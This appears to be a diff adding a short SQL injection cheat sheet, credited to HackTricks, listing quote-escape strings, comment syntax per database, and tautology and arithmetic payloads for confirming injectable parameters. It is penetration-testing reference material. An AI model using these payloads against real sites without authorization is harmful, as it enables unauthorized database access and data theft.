@@ -1,0 +1,32 @@
+# SQLi entry-point / context detection. Source: HackTricks. Try each to find how your input sits in
+# the query (watch for break/error), then FIX the query (balance it, or append a comment to kill the rest).
+
+## Context escapes (try in order)
+[nothing]
+'
+"
+`
+')
+")
+`)
+'))
+"))
+`))
+
+## Comments (per DBMS)
+# MySQL:      #comment   |   -- comment   (NOTE the space after --)   |   /*comment*/   |   /*! MYSQL */
+# PostgreSQL: --comment  |   /*comment*/
+# MSSQL:      --comment  |   /*comment*/
+# Oracle:     --comment
+# SQLite:     --comment  |   /*comment*/
+# HQL:        (no comments supported)
+
+## Confirm — boolean (same content as baseline = SQLi)
+1 or 1=1--
+1' or 1=1--
+1" or 1=1--
+' or '1'='1
+1 and 1=2--          # should be FALSE / different
+
+## Confirm — math (?id=1 and ?id=2-1 same result = SQLi)
+2-1
